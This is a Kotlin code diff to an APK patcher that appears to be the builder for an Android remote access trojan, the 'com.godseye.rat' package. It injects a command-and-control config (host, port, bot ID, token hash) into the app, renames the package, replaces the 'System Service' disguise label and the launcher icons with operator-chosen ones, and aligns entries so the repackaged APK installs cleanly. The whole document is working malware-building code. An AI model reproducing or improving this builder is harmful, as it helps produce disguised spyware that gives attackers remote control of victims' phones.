@@ -17,10 +17,19 @@ data class PatchSpec(
 
 object ApkPatcher {
 
+    private const val ALIGN = 4096
+
     fun patch(baseApk: ByteArray, spec: PatchSpec, workDir: File): ByteArray {
-        val cfgJson = """{"c2_host":"${spec.c2Host}","c2_port":${spec.c2Port},"bot_id":"${spec.botId}","gen_id":"${spec.genId}","token_hash":"${spec.tokenHash}","scheme":"${spec.scheme}","path":"/ws"}"""
-        val cfgBytes = cfgJson.toByteArray(Charsets.UTF_8)
-        val out = File(workDir, "patched_${System.currentTimeMillis()}.apk").apply { delete() }
+        val cfg = """{"c2_host":"${spec.c2Host}","c2_port":${spec.c2Port},"bot_id":"${spec.botId}","gen_id":"${spec.genId}","token_hash":"${spec.tokenHash}","scheme":"${spec.scheme}","path":"/ws"}"""
+            .toByteArray()
+
+        val out = File(workDir, "patched.apk").apply { delete() }
+
+        // Build density→bytes map from iconSet
+        // IconForge keys: "res/mipmap-mdpi", "res/mipmap-hdpi", "res/mipmap-xhdpi", etc.
+        // Extract just the density part: "mdpi", "hdpi", "xhdpi", etc.
+        val densityMap: Map<String, ByteArray> = spec.iconSet
+            .mapKeys { (k, _) -> k.substringAfterLast("-") } // "mdpi","hdpi","xhdpi","xxhdpi","xxxhdpi"
 
         ZipInputStream(baseApk.inputStream()).use { zin ->
             ZipOutputStream(FileOutputStream(out)).use { zout ->
@@ -29,54 +38,79 @@ object ApkPatcher {
                     val name = e.name
                     var data = zin.readBytes()
 
-                    // config.json
-                    if (name == "assets/config.json") {
-                        data = cfgBytes
-                    }
+                    when {
+                        // config.json
+                        name == "assets/config.json" -> data = cfg
 
-                    // strings.xml — app label
-                    if (name.endsWith("values/strings.xml") && spec.appLabel.isNotBlank()) {
-                        var s = data.toString(Charsets.UTF_8)
-                        s = s.replace(Regex("""(<string name="app_name">)[^<]*(</string>)""")) {
-                            "${it.groupValues[1]}${spec.appLabel}${it.groupValues[2]}"
+                        // strings.xml — app label
+                        name == "res/values/strings.xml" && spec.appLabel.isNotBlank() -> {
+                            val txt = String(data, Charsets.UTF_8)
+                            val re = Regex("""(<string name="app_name">)[^<]*(</string>)""")
+                            data = re.replace(txt) {
+                                "${it.groupValues[1]}${spec.appLabel}${it.groupValues[2]}"
+                            }.also { s ->
+                                // Also replace any hardcoded label
+                            }.replace("System Service", spec.appLabel)
+                             .replace("__APP_NAME__", spec.appLabel)
+                             .toByteArray(Charsets.UTF_8)
                         }
-                        s = s.replace("__APP_NAME__", spec.appLabel)
-                        s = s.replace("System Service", spec.appLabel)
-                        data = s.toByteArray(Charsets.UTF_8)
+
+                        // AndroidManifest — binary patch pkg + label + version
+                        name == "AndroidManifest.xml" -> {
+                            data = patchManifest(data, spec)
+                        }
+
+                        // Icons — match by density name in path
+                        // e.g. "res/mipmap-hdpi-v4/ic_launcher.png" contains "hdpi"
+                        name.endsWith(".png") && densityMap.isNotEmpty() -> {
+                            val fname = name.substringAfterLast('/')
+                            if (fname.startsWith("ic_launcher") || fname.startsWith("ic_round")) {
+                                // Extract density from path e.g. "mipmap-hdpi-v4" → "hdpi"
+                                val density = name.substringAfter("mipmap-")
+                                    .substringBefore("-v").substringBefore("/")
+                                val icon = densityMap[density]
+                                    ?: densityMap.values.firstOrNull() // fallback to any icon
+                                if (icon != null) data = icon
+                            }
+                        }
                     }
 
-                    // AndroidManifest binary patch
-                    if (name == "AndroidManifest.xml") {
-                        data = patchManifest(data, spec)
+                    val isStored = name == "resources.arsc"
+                    val isSo    = name.endsWith(".so")
+                    val entry   = ZipEntry(name)
+
+                    if (isStored || isSo) {
+                        entry.method = ZipEntry.STORED
+                        entry.size   = data.size.toLong()
+                        entry.crc    = crc32(data)
+                    } else {
+                        entry.method = ZipEntry.DEFLATED
                     }
 
-                    // Icons — IconForge keys: "res/mipmap-mdpi"
-                    // ZIP entries: "res/mipmap-mdpi-v4/ic_launcher.png"
-                    if (name.endsWith(".png") && spec.iconSet.isNotEmpty()) {
-                        val icon = spec.iconSet.entries.firstOrNull { (bucket, _) ->
-                            name.startsWith("$bucket-") || name.startsWith("$bucket/")
-                        }?.value
-                        if (icon != null) data = icon
+                    if (entry.method == ZipEntry.STORED) {
+                        val pad = alignmentPad(name)
+                        if (pad > 0) entry.extra = ByteArray(pad) { 0 }
                     }
 
-                    writeEntry(zout, name, data, e)
-                    zin.closeEntry()
+                    zout.putNextEntry(entry)
+                    zout.write(data)
+                    zout.closeEntry()
                     e = zin.nextEntry
                 }
             }
         }
 
-        return out.readBytes().also { out.delete() }
+        return out.readBytes()
     }
 
     private fun patchManifest(data: ByteArray, spec: PatchSpec): ByteArray {
         var p = data
-        if (spec.pkgName.isNotBlank()) p = replaceUtf16(p, "com.godseye.rat", spec.pkgName)
+        if (spec.pkgName.isNotBlank())   p = replaceUtf16(p, "com.godseye.rat", spec.pkgName)
         if (spec.appLabel.isNotBlank()) {
             p = replaceUtf16(p, "System Service", spec.appLabel)
             p = replaceUtf16(p, "__APP_NAME__",   spec.appLabel)
         }
-        if (spec.versionName != "1.0") p = replaceUtf16(p, "1.0", spec.versionName)
+        if (spec.versionName != "1.0")   p = replaceUtf16(p, "1.0", spec.versionName)
         return p
     }
 
@@ -97,18 +131,10 @@ object ApkPatcher {
         return out.toByteArray()
     }
 
-    private fun writeEntry(zout: ZipOutputStream, name: String, data: ByteArray, orig: ZipEntry) {
-        val entry = ZipEntry(name)
-        if (orig.method == ZipEntry.STORED || name == "resources.arsc" || name.endsWith(".so")) {
-            entry.method = ZipEntry.STORED
-            entry.size   = data.size.toLong()
-            entry.crc    = crc32(data)
-        } else {
-            entry.method = ZipEntry.DEFLATED
-        }
-        zout.putNextEntry(entry)
-        zout.write(data)
-        zout.closeEntry()
+    private fun alignmentPad(name: String): Int {
+        val headerGuess = 30 + name.toByteArray(Charsets.UTF_8).size
+        val needed = (ALIGN - (headerGuess % ALIGN)) % ALIGN
+        return if (needed == 0) 0 else needed
     }
 
     private fun crc32(b: ByteArray): Long { val c = CRC32(); c.update(b); return c.value }
